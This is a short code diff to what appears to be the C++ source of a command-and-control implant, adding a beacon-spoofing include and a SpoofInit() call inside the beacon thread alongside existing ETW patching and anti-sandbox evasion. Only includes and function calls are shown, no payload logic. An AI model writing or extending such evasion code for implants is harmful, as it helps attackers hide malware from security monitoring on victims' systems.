@@ -8,6 +8,7 @@
 #include "api_resolver/resolver.h"
 #include "evasion/patching/etw_patching.h"
 #include "evasion/anti-sandbox/antisandbox.h"
+#include "evasion/spoof/spoof_beacon.h"
 
 extern "C" HINSTANCE hAppInstance;
 
@@ -35,6 +36,7 @@ static DWORD WINAPI BeaconThread(LPVOID lpParameter) {
     (void)lpParameter;
 
     etwpatching();
+    SpoofInit();
 
     AgentConfig cfg = GetAgentConfig();
     TargetInfo  info = {};
